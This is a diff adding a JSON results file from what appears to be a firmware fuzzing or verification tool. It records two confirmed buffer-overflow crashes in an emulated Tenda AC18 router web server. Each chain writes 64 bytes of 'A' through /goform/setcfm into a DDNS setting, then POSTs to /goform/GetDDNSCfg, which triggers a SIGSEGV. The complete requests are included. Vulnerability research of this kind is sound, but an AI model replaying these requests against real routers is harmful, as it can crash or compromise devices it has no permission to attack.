@@ -1,0 +1,218 @@
+{
+  "counts": {
+    "crash": 2,
+    "no-crash": 0,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 2,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 2,
+  "positive": 2,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 0.6,
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\nDate: Thu Dec 24 08:40:24 2026\r\n",
+    "resp_len": 76,
+    "runtime": "chroot+qemu-arm",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 1,
+      "function": "formGetSysToolDDNS",
+      "address": "0x77c84",
+      "endpoint": "/goform/GetDDNSCfg",
+      "recipe_id": "tenda-ac18-formgetsystoolddns-pre-request",
+      "request_source": "recipe",
+      "source": "GetValue",
+      "source_param": "adv.ddns1.type",
+      "sink": "GetValue",
+      "sink_category": "bof",
+      "via": "v16",
+      "verdict": "dynamic_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "formGetSysToolDDNS",
+            "sink": "GetValue",
+            "sink_category": "bof",
+            "param": "adv.ddns1.type",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/GetDDNSCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "79",
+              "Connection": "close"
+            },
+            "body": "adv.ddns1.type=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "adv.ddns1.type 塞 64 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": -11,
+            "signal": "SIGSEGV",
+            "elapsed": 0.3,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": "webs: Listening for HTTP requests at address 192.168.0.1\n[nvshim] loaded\n[nvshim] loaded\nsh: can't create /proc/sys/kernel/core_pattern: nonexistent directory\n[nvshim] loaded\nsh: can't create /etc/httpd.pid: Permission denied\n[nvshim] loaded\nsh: can't create /proc/sys/net/ipv4/tcp_timestamps: nonexistent directory\n[nvshim] loaded\nsh: syntax error: unexpected \"(\"\n"
+          },
+          "pre_requests": [
+            {
+              "req": {
+                "function": "formGetSysToolDDNS",
+                "sink": "GetValue",
+                "sink_category": "bof",
+                "param": "adv.ddns1.type",
+                "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+                "path": "/goform/setcfm",
+                "method": "POST",
+                "host": "192.168.0.1",
+                "port": 80,
+                "headers": {
+                  "Content-Type": "application/x-www-form-urlencoded",
+                  "Host": "192.168.0.1:80",
+                  "Connection": "close",
+                  "Content-Length": "99"
+                },
+                "body": "save=1&name0=adv.ddns1.type&value0=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+                "channel": "pre-request",
+                "desc": "pre-request: /goform/setcfm"
+              },
+              "result": {
+                "status": "no-crash",
+                "exit": null,
+                "signal": "",
+                "elapsed": 0.6,
+                "resp": "ok",
+                "resp_len": 2,
+                "runtime": "chroot+qemu-arm",
+                "stderr": ""
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "chain_index": 2,
+      "function": "formGetSysToolDDNS",
+      "address": "0x77c84",
+      "endpoint": "/goform/GetDDNSCfg",
+      "recipe_id": "tenda-ac18-formgetsystoolddns-pre-request",
+      "request_source": "recipe",
+      "source": "GetValue",
+      "source_param": "adv.ddns1.user",
+      "sink": "GetValue",
+      "sink_category": "bof",
+      "via": "v15",
+      "verdict": "dynamic_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "formGetSysToolDDNS",
+            "sink": "GetValue",
+            "sink_category": "bof",
+            "param": "adv.ddns1.user",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/GetDDNSCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "79",
+              "Connection": "close"
+            },
+            "body": "adv.ddns1.user=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "adv.ddns1.user 塞 64 字节 数据"
+          },
+          "result": {
+            "status": "crash",
+            "exit": -11,
+            "signal": "SIGSEGV",
+            "elapsed": 0.2,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": "webs: Listening for HTTP requests at address 192.168.0.1\n[nvshim] loaded\n[nvshim] loaded\nsh: can't create /proc/sys/kernel/core_pattern: nonexistent directory\n[nvshim] loaded\nsh: can't create /etc/httpd.pid: Permission denied\n[nvshim] loaded\nsh: can't create /proc/sys/net/ipv4/tcp_timestamps: nonexistent directory\n[nvshim] loaded\nsh: syntax error: unexpected \"(\"\n"
+          },
+          "pre_requests": [
+            {
+              "req": {
+                "function": "formGetSysToolDDNS",
+                "sink": "GetValue",
+                "sink_category": "bof",
+                "param": "adv.ddns1.user",
+                "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+                "path": "/goform/setcfm",
+                "method": "POST",
+                "host": "192.168.0.1",
+                "port": 80,
+                "headers": {
+                  "Content-Type": "application/x-www-form-urlencoded",
+                  "Host": "192.168.0.1:80",
+                  "Connection": "close",
+                  "Content-Length": "99"
+                },
+                "body": "save=1&name0=adv.ddns1.user&value0=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+                "channel": "pre-request",
+                "desc": "pre-request: /goform/setcfm"
+              },
+              "result": {
+                "status": "no-crash",
+                "exit": null,
+                "signal": "",
+                "elapsed": 1.8,
+                "resp": "ok",
+                "resp_len": 2,
+                "runtime": "chroot+qemu-arm",
+                "stderr": ""
+              }
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "armel",
+    "runtime": "chroot+qemu-arm",
+    "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18",
+    "binary_sha256": "addecb1e2d5e7befe200b75d925c52d84f3d60db5f18c1071136648e0f70d388",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 1,
+    "timeout": 5.0,
+    "cmd": null,
+    "check": null,
+    "one_shot": false,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/ac15-rootfs",
+    "host": "192.168.0.1",
+    "bootstrap_path": "/main.html",
+    "use_recipes": true
+  },
+  "generated_at": 1798101628.1135213,
+  "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18"
+}
